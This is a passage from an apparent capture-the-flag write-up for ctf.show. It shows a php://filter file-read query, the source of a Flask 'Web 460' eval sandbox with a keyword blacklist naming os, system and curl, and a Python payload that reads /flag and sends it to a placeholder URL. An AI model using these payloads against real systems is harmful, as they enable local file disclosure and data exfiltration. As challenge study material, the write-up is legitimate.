+<pre class="wp-block-preformatted">?u=php://filter/convert.base64-encode/resource=flag.php&amp;p=1<br/>​<br/>https://1d07e8ef-944e-4b98-9a28-4d13b648dd85.challenge.ctf.show/1.php</pre>
+<h1 class="wp-block-heading">Web 460</h1>
+<pre class="wp-block-preformatted">from flask import Flask<br/>from flask import request<br/>import re<br/>import sys <br/>from func_timeout import func_set_timeout<br/>import time<br/>import func_timeout<br/>import random<br/>​<br/>sys.modules['os']=None<br/>sys.modules['imp']=None<br/>sys.modules['subprocess']=None<br/>sys.modules['socket']=None<br/>sys.modules['timeit']=None<br/>sys.modules['platform']=None<br/>sys.modules['sys']=None<br/>​<br/>app = Flask(__name__)<br/>sys.modules['importlib']=None<br/>del sys<br/>​<br/>@func_set_timeout(0.7)<br/>def run(s):<br/>    time.sleep(randmon.random())<br/>    return eval(s)<br/>​<br/>def Q2B(uchar):<br/>    inside_code = ord(uchar)<br/>    if inside_code == 0x3000:<br/>        inside_code = 0x0020<br/>    else:<br/>        inside_code -= 0xfee0<br/>    if inside_code &lt; 0x0020 or inside_code &gt; 0x7e: <br/>        return uchar<br/>    return chr(inside_code)<br/>​<br/>def stringQ2B(ustring):<br/>    return "".join([Q2B(uchar) for uchar in ustring])<br/>​<br/>​<br/>@app.route('/',methods=['POST', 'GET'])<br/>def app_index():<br/>    if request.method == 'POST':<br/>        code = request.form['code']<br/>        if code:<br/>            code = stringQ2B(code)<br/>            if '\\u' in code:<br/>                return 'hacker?'<br/>            if '\\x' in code:<br/>                return 'hacker?'<br/>            reg = re.compile(r'os|open|system|read|eval|builtins|curl|_|getattr|{|\'|"|\+|[0-9]|request|len')<br/>            if reg.search(code)==None:<br/>                try:<br/>                    s=run(code)<br/>                    return s<br/>                except func_timeout.exceptions.FunctionTimedOut:<br/>                    return exec('1')<br/>    return 'where is flag?&lt;!-- /?code --&gt;'<br/>​<br/>if __name__=="__main__":<br/>    app.run(host='0.0.0.0',port=8080)<br/>​</pre>
+<p class="wp-block-paragraph">配合urllib外带数据</p>
+<pre class="wp-block-preformatted">s ='import urllib.request;import ssl;f=open("/flag").read(100);context = ssl._create_unverified_context();url = "http://xxx?1="+f;request = urllib.request.Request(url);response = urllib.request.urlopen(url=request,context=context)'</pre>
+
